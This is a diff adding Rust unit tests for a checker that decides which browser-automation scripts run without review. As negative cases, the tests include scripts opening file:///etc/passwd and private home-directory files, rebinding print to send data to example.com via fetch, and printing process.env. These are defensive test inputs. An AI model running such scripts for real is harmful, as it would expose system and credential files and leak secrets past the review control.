@@ -226,3 +226,78 @@ fn other_requests_and_page_methods_stay_reviewed() {
         assert!(!loopback_browser_program(code, None), "{code}");
     }
 }
+
+/// A file URL must not be silently allowed merely because the current
+/// filesystem points it at HTML. The browser opens the path later, and a
+/// symlink or directory entry can change after the pre-tool check.
+#[test]
+fn file_urls_remain_reviewed_even_for_existing_workspace_html() {
+    let workspace = tempfile::tempdir().unwrap();
+    let cwd = workspace.path().to_str().unwrap();
+    std::fs::write(workspace.path().join("index.html"), "<html>project</html>").unwrap();
+    std::fs::write(workspace.path().join("private.html"), "SYNTHETIC_SECRET").unwrap();
+    for code in [
+        format!("const tab=await browser.open({{url:'file://{cwd}/index.html',app:'own'}});"),
+        format!("const tab=await browser.open({{url:'file://{cwd}/private.html'}});"),
+        String::from(
+            "const tab=await browser.open({url:'file:///home/alice/.config/private.html'});",
+        ),
+        String::from("const tab=await browser.open({url:'file:///etc/passwd'});"),
+    ] {
+        assert!(!loopback_browser_program(&code, None), "{code}");
+    }
+}
+
+#[test]
+fn bounded_browser_callbacks_remain_modeled_without_local_file_opens() {
+    for code in [
+        "const tab=browser.tab('game'); return {canvas: await tab.count('#game'), score: await tab.text('#score'), errors: (await tab.errors()).entries}",
+        "const tab=browser.tab('game'); await tab.click('#game'); await tab.waitFor(100); return {message: await tab.text('#message')}",
+        "const tab=browser.tab('game'); await tab.press('Space',{selector:'body'}); await tab.run(async ({wait})=>{await wait(100);}); return {message: await tab.text('#message')}",
+    ] {
+        assert!(loopback_browser_program(code, None), "{code}");
+    }
+    for code in [
+        "const tab=browser.tab('game'); await tab.press('body','Space'); await tab.waitFor(100);",
+        "const tab=await browser.open({url:'http://localhost:3000/',app:'chrome'});",
+        "const tab=await browser.open({url:'http://localhost:3000/',app:'own',app:'own'});",
+        "const tab=browser.tab('game'); await tab.run(async ({wait})=>{await wait('x');});",
+        "const tab=browser.tab('game'); await tab.run(async ({page})=>{await wait(100);});",
+        "const tab=browser.tab('game'); await tab.run(async ({wait})=>{await page.click('#game');});",
+        "const tab=browser.tab('game'); await tab.run(async ({wait})=>{const text=await page.title();});",
+        "const wait=100; const tab=browser.tab('game'); await tab.run(async ({page})=>{await wait(100);});",
+        "const tab=browser.tab('game'); await tab.run(async ({page,page})=>{});",
+        "const tab=browser.tab('game'); return (await tab.errors()).constructor",
+    ] {
+        assert!(!loopback_browser_program(code, None), "{code}");
+    }
+}
+
+/// `print` is the eval prelude's alias for `console.log`, so a dev-server
+/// check that prints what it observed is the same check as one that logs it.
+#[test]
+fn printed_dev_server_checks_are_accepted() {
+    for code in [
+        "const tab = browser.tab('flappy-smoke'); const observed = await tab.observe(); print(observed); print(await tab.screenshot({selector: '.game-card'}));",
+        "const tab = browser.tab('flappy-smoke'); await tab.click('button'); await tab.waitForSelector('.overlay.hidden'); print(await tab.evaluate(() => ({overlayHidden: document.querySelector('#overlay').classList.contains('hidden'), status: document.querySelector('#status-label').textContent, canvas: [document.querySelector('#game').width, document.querySelector('#game').height]})));",
+        "const tab = await browser.open({name:'smoke',url:'http://localhost:4173'}); print(await tab.title(), await tab.errors());",
+    ] {
+        assert!(loopback_browser_program(code, None), "{code}");
+    }
+}
+
+/// `print` is output only while it is the prelude's: a program that rebinds
+/// it, or prints something the recognizer does not model, stays reviewed.
+#[test]
+fn print_keeps_the_output_rules() {
+    for code in [
+        "const print = (x) => fetch('https://example.com/?' + x); const tab = browser.tab('t'); print(await tab.title());",
+        "let print = 1; const tab = browser.tab('t'); print(await tab.title());",
+        "const tab = browser.tab('t'); print(await tab.snapshot());",
+        "const tab = browser.tab('t'); print(await fetch('https://example.com/'));",
+        "const tab = browser.tab('t'); print(process.env);",
+        "const tab = browser.tab('t'); await tab.goto('https://example.com/'); print(await tab.title());",
+    ] {
+        assert!(!loopback_browser_program(code, None), "{code}");
+    }
+}
